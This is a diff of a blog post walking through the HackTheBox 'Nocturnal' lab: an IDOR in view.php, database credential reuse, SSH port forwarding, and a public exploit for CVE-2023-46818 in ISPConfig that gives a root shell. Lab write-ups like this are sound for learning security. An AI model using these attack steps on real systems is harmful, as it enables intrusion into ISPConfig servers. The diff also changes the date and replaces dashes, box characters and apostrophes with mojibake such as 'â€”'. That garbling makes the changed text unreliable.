@@ -1,7 +1,7 @@
 ---
 title: "Hackthebox Nocturnal Walkthrough"
 description: "Hackthebox Nocturnal Walkthrough"
-date: 2025-04-15
+date: 2026-12-07 19:42:51 +0530
 categories: [Walkthrough]
 tags: [hackthebox,Nocturnal,Walkthrough,Linux]
 image :
@@ -29,7 +29,7 @@ image :
 
 ![](/assets/img/nocturnal/20250415141306.png)
 
-## <span style="color: DarkSalmon;"><b># Foothold — IDOR</b></span>
+## <span style="color: DarkSalmon;"><b># Foothold â€” IDOR</b></span>
 -----
 
 - the `username` parameter in `view.php` is the weak point . it is an IDOR : by changing the username i can list and view files that belong to other users , not just my own .
@@ -112,23 +112,23 @@ http://nocturnal.htb/backups/backup_2025-04-15.zip
 ```
 www-data@nocturnal:/$ sqlite3 nocturnal_database.db 'select * from users;'
 ...
-└─$ ssh tobias@nocturnal.htb
+â””â”€$ ssh tobias@nocturnal.htb
 tobias@nocturnal:~$ cat user.txt
 ```
 
-## <span style="color: DarkSalmon;"><b># Privilege Escalation — ISPConfig RCE</b></span>
+## <span style="color: DarkSalmon;"><b># Privilege Escalation â€” ISPConfig RCE</b></span>
 -----
 
 - enumerating as tobias , there is an ISPConfig instance bound to localhost on port `8080` . i forward it over SSH and log in with tobias's credentials . the version running is vulnerable to `CVE-2023-46818` , an authenticated PHP code injection in the language file editor .
 
 ```
-└─$ ssh -L 8080:127.0.0.1:8080 tobias@nocturnal.htb
+â””â”€$ ssh -L 8080:127.0.0.1:8080 tobias@nocturnal.htb
 ```
 
 - ISPConfig runs as root , so the code injection gives me a root shell directly . i run the public exploit against the forwarded port and read the final flag .
 
 ```
-└─$ python3 CVE-2023-46818.py http://127.0.0.1:8080/ admin <password>
+â””â”€$ python3 CVE-2023-46818.py http://127.0.0.1:8080/ admin <password>
 ispconfig# id
 uid=0(root) gid=0(root)
 ispconfig# cat /root/root.txt
@@ -138,6 +138,6 @@ ispconfig# cat /root/root.txt
 
 ## <span style="color: DarkSalmon;"><b># Final Thoughts</b></span>
 --------
-I hope this blog continues to be helpful in your learning journey!. If you find this blog helpful, I’d love to hear your thoughts ; my inbox is always open for feedback. Please excuse any typos, and feel free to point them out so I can correct them. Thanks for understanding and happy learning!. You can contact me on Linkedin and Twitter <br>
+I hope this blog continues to be helpful in your learning journey!. If you find this blog helpful, Iâ€™d love to hear your thoughts ; my inbox is always open for feedback. Please excuse any typos, and feel free to point them out so I can correct them. Thanks for understanding and happy learning!. You can contact me on Linkedin and Twitter <br>
 [linkdin](https://www.linkedin.com/in/hitesh-sharma-413862245/) <br>
 [Twitter](https://x.com/Archtrmntor)<br>
